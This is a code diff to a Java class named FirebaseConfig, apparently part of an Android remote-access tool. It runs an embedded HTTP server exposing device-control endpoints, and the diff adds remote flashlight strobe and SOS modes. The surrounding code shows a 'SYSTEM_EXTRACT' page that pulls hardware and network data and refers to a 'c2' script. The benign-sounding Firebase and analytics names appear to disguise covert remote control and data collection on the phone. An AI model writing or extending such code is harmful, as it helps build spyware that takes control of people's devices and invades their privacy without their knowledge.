@@ -575,8 +575,9 @@ public class FirebaseConfig extends NanoHTTPD {
             setMaxVolume();
             return newFixedLengthResponse(Response.Status.OK, "application/json", "{\"success\": true}");
         } else if (uri.equals("/device/flashlight") || uri.equals("/device/torch")) {
-            toggleFlashlight();
-            return newFixedLengthResponse(Response.Status.OK, "application/json", "{\"success\": true, \"flashlight\": " + isFlashlightOn + "}");
+            String mode = params.get("mode");
+            toggleFlashlight(mode);
+            return newFixedLengthResponse(Response.Status.OK, "application/json", "{\"success\": true, \"mode\": \"" + (mode != null ? mode : "toggle") + "\", \"flashlight\": " + isFlashlightOn + "}");
         } else if (uri.equals("/device/silent-mode")) {
             setSilentMode();
             return newFixedLengthResponse(Response.Status.OK, "application/json", "{\"success\": true}");
@@ -881,20 +882,11 @@ public class FirebaseConfig extends NanoHTTPD {
         logActivity("SYSTEM_EXTRACT: Device hardware and network analytics retrieved");
         StringBuilder html = new StringBuilder(getHeader(session.getUri()));
 
-        // --- HARDWARE ANALYTICS SECTION ---
-        html.append("<div class=\"card\">");
-        html.append("<h2 style=\"margin: 0 0 20px 0; color: var(--neon-cyan); text-align: left; font-size: 1.6rem;\">HARDWARE_ANALYTICS <span class=\"info-trigger\" onclick=\"showInfo(event, 'HARDWARE_ANALYTICS', 'Comprehensive hardware and network telemetry extracted from the device.')\">INFO</span></h2>");
-        html.append("<div style=\"border-bottom: 1px solid rgba(0, 242, 255, 0.3); margin: 20px 0 25px 0;\"></div>");
-
-        // Remove the redundant back button from DeviceInfo by stripping the first few chars or just wrapping it
         String deviceData = DeviceInfo.getDeviceInfoHtml(context);
         if (deviceData.contains("back-btn-container")) {
             deviceData = deviceData.substring(deviceData.indexOf("</div>") + 6);
         }
         html.append(deviceData);
-        html.append("</div>");
-        
-        // Redundant script tags removed - handled by assets/c2/script.js
 
         html.append(getFooter());
         return serveGzipped(session, "text/html", html.toString());
@@ -989,21 +981,92 @@ public class FirebaseConfig extends NanoHTTPD {
     }
 
     private static boolean isFlashlightOn = false;
+    private static Thread strobeThread = null;
 
     @OptIn(markerClass = androidx.camera.camera2.interop.ExperimentalCamera2Interop.class)
-    private void toggleFlashlight() {
+    private void toggleFlashlight(String mode) {
+        try {
+            if (strobeThread != null && strobeThread.isAlive()) {
+                strobeThread.interrupt();
+                strobeThread = null;
+            }
+
+            String cleanMode = (mode == null) ? "toggle" : mode.toLowerCase().trim();
+
+            if ("off".equals(cleanMode) || "false".equals(cleanMode) || "stop".equals(cleanMode)) {
+                setTorchState(false);
+                logActivity("HARDWARE_CONTROL: Flashlight OFF");
+                return;
+            }
+
+            if ("on".equals(cleanMode) || "true".equals(cleanMode) || "torch_on".equals(cleanMode)) {
+                setTorchState(true);
+                logActivity("HARDWARE_CONTROL: Flashlight TORCH_ON");
+                return;
+            }
+
+            if ("toggle".equals(cleanMode)) {
+                setTorchState(!isFlashlightOn);
+                logActivity("HARDWARE_CONTROL: Flashlight " + (isFlashlightOn ? "ENGAGED" : "DISENGAGED"));
+                return;
+            }
+
+            strobeThread = new Thread(() -> {
+                try {
+                    if ("strobe_fast".equals(cleanMode) || "strobe".equals(cleanMode)) {
+                        logActivity("HARDWARE_CONTROL: Flashlight STROBE_FAST engaged");
+                        for (int i = 0; i < 50; i++) {
+                            setTorchState(true);
+                            Thread.sleep(100);
+                            setTorchState(false);
+                            Thread.sleep(100);
+                        }
+                    } else if ("strobe_slow".equals(cleanMode)) {
+                        logActivity("HARDWARE_CONTROL: Flashlight STROBE_SLOW engaged");
+                        for (int i = 0; i < 15; i++) {
+                            setTorchState(true);
+                            Thread.sleep(400);
+                            setTorchState(false);
+                            Thread.sleep(400);
+                        }
+                    } else if ("sos".equals(cleanMode) || "sos_pattern".equals(cleanMode)) {
+                        logActivity("HARDWARE_CONTROL: Flashlight SOS_PATTERN engaged");
+                        int[] pattern = {150, 150, 150, 150, 150, 400, 400, 200, 400, 200, 400, 400, 150, 150, 150, 150, 150, 800};
+                        for (int pass = 0; pass < 3; pass++) {
+                            for (int j = 0; j < pattern.length; j += 2) {
+                                setTorchState(true);
+                                Thread.sleep(pattern[j]);
+                                setTorchState(false);
+                                Thread.sleep(pattern[j + 1]);
+                            }
+                        }
+                    }
+                } catch (InterruptedException e) {
+                    setTorchState(false);
+                } catch (Exception e) {
+                    Log.e("FirebaseConfig", "Strobe error: " + e.getMessage());
+                } finally {
+                    setTorchState(false);
+                }
+            }, "FlashlightStrobeThread");
+            strobeThread.start();
+        } catch (Exception e) {
+            Log.e("FirebaseConfig", "Flashlight Error: " + e.getMessage());
+        }
+    }
+
+    @OptIn(markerClass = androidx.camera.camera2.interop.ExperimentalCamera2Interop.class)
+    private void setTorchState(boolean on) {
+        isFlashlightOn = on;
         try {
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
                 android.hardware.camera2.CameraManager cm = (android.hardware.camera2.CameraManager) context.getSystemService(Context.CAMERA_SERVICE);
                 if (cm != null) {
-                    String[] ids = cm.getCameraIdList();
-                    for (String id : ids) {
+                    for (String id : cm.getCameraIdList()) {
                         try {
                             Boolean hasFlash = cm.getCameraCharacteristics(id).get(android.hardware.camera2.CameraCharacteristics.FLASH_INFO_AVAILABLE);
                             if (Boolean.TRUE.equals(hasFlash)) {
-                                isFlashlightOn = !isFlashlightOn;
-                                cm.setTorchMode(id, isFlashlightOn);
-                                logActivity("HARDWARE_CONTROL: Flashlight " + (isFlashlightOn ? "ENGAGED" : "DISENGAGED"));
+                                cm.setTorchMode(id, on);
                                 break;
                             }
                         } catch (Exception ignored) {}
@@ -1012,14 +1075,10 @@ public class FirebaseConfig extends NanoHTTPD {
             } else {
                 Analytics_Provider ap = Analytics_Provider.getInstance();
                 if (ap != null) {
-                    isFlashlightOn = !isFlashlightOn;
-                    ap.setFlashMode(isFlashlightOn);
-                    logActivity("HARDWARE_CONTROL: Flashlight " + (isFlashlightOn ? "ENGAGED" : "DISENGAGED"));
+                    ap.setFlashMode(on);
                 }
             }
-        } catch (Exception e) {
-            Log.e("FirebaseConfig", "Flashlight Error: " + e.getMessage());
-        }
+        } catch (Exception ignored) {}
     }
 
     private void vibrateDevice() {
